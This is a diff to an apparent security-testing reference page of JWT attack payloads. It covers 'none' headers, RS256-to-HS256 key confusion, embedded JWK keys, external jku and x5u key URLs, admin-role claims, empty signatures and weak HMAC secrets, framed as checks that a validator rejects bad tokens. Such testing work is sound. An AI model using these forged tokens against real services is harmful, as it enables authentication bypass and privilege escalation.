@@ -36,9 +36,13 @@ layout:
 JWT attacks abuse unsafe assumptions made while parsing or validating a signed token. Common failure points include accepted algorithms, attacker-controlled key references, weak signing keys, and claims that are trusted without verification.
 {% endhint %}
 
+Header and claim objects below are components, not complete signed tokens. Encode components with unpadded Base64url and join them as `header.payload.signature`. Changing a signed component normally invalidates the signature; acceptance, not a decoded role value, is the result to verify.
+
 <details open>
 
 <summary>Algorithm Handling</summary>
+
+Only lowercase `none` is the registered unsigned algorithm. The case variants are deliberately invalid inputs for checking rejection, not interchangeable valid identifiers. Algorithm-confusion checks require a validator that accepts an RSA public key as an HMAC key.
 
 {% code title="Unsigned-token header" overflow="wrap" %}
 ```json
@@ -66,13 +70,13 @@ JWT attacks abuse unsafe assumptions made while parsing or validating a signed t
 
 {% code title="RS256-to-HS256 key confusion" overflow="wrap" %}
 ```text
-{"alg":"HS256","typ":"JWT"} signed with RSA public key
+{"alg":"HS256","typ":"JWT"} signed using RSA public-key bytes as the HMAC key
 ```
 {% endcode %}
 
 {% code title="RS384-to-HS384 key confusion" overflow="wrap" %}
 ```text
-{"alg":"HS384","typ":"JWT"} signed with RS384 public key
+{"alg":"HS384","typ":"JWT"} signed using RSA public-key bytes as the HMAC key
 ```
 {% endcode %}
 
@@ -84,19 +88,21 @@ JWT attacks abuse unsafe assumptions made while parsing or validating a signed t
 
 {% code title="Embedded symmetric JWK" overflow="wrap" %}
 ```json
-{"alg":"HS256","typ":"JWT","jwk":{"kty":"oct","k":"<attacker-key>"}}
+{"alg":"HS256","typ":"JWT","jwk":{"kty":"oct","k":"cHJvYmU"}}
 ```
 {% endcode %}
 
+Here `k` is unpadded Base64url for the illustrative bytes `probe`, not a literal key string. Sign the token using those same bytes; this weak demonstration key only tests whether a validator incorrectly trusts a header-supplied key.
+
 {% code title="External JWKS location" overflow="wrap" %}
 ```json
-{"alg":"RS256","typ":"JWT","jku":"https://attacker.com/.well-known/jwks.json"}
+{"alg":"RS256","typ":"JWT","jku":"https://callback.example/.well-known/jwks.json"}
 ```
 {% endcode %}
 
 {% code title="External certificate location" overflow="wrap" %}
 ```json
-{"alg":"RS256","typ":"JWT","x5u":"https://attacker.com/key.crt"}
+{"alg":"RS256","typ":"JWT","x5u":"https://callback.example/key.crt"}
 ```
 {% endcode %}
 
@@ -118,9 +124,11 @@ JWT attacks abuse unsafe assumptions made while parsing or validating a signed t
 
 <summary>Claim Changes</summary>
 
+Preserve the surrounding token structure and vary one claim at a time. Role and email fields are application-specific; issuer and audience must match the application's expected values.
+
 {% code title="Privileged subject and role" overflow="wrap" %}
 ```json
-{"sub":"admin","role":"admin","iat":...}
+{"sub":"admin","role":"admin","iat":1700000000}
 ```
 {% endcode %}
 
@@ -132,7 +140,7 @@ JWT attacks abuse unsafe assumptions made while parsing or validating a signed t
 
 {% code title="Subject and email mismatch" overflow="wrap" %}
 ```json
-{"sub":"victim","email":"attacker@evil.com"}
+{"sub":"victim","email":"other@example.test"}
 ```
 {% endcode %}
 
@@ -154,17 +162,21 @@ JWT attacks abuse unsafe assumptions made while parsing or validating a signed t
 
 <summary>Signature Validation</summary>
 
+The token strings are concrete negative-validation examples. The HMAC-secret entries describe signing candidates rather than ready-made tokens; generate a signature over the exact encoded header and payload before comparing acceptance.
+
 {% code title="Two-part compact token" overflow="wrap" %}
 ```text
-eyJ...eyJ... (no signature part)
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJkZW1vIn0
 ```
 {% endcode %}
 
-{% code title="Padded empty signature" overflow="wrap" %}
+{% code title="Empty signature segment" overflow="wrap" %}
 ```text
-eyJ...eyJ...AA==
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJkZW1vIn0.
 ```
 {% endcode %}
+
+The first example omits the third segment and is malformed. The second retains all three segments but supplies an empty HS256 signature; it should fail signature verification. Both encode `{"sub":"demo"}`. An unsigned `none` token also has a trailing dot, but requires a different header. `AA==` encodes a zero byte with padding; it is not an empty signature.
 
 {% code title="Empty HMAC secret" overflow="wrap" %}
 ```text
@@ -179,4 +191,3 @@ Sign with "secret", "password", "123456"
 {% endcode %}
 
 </details>
-
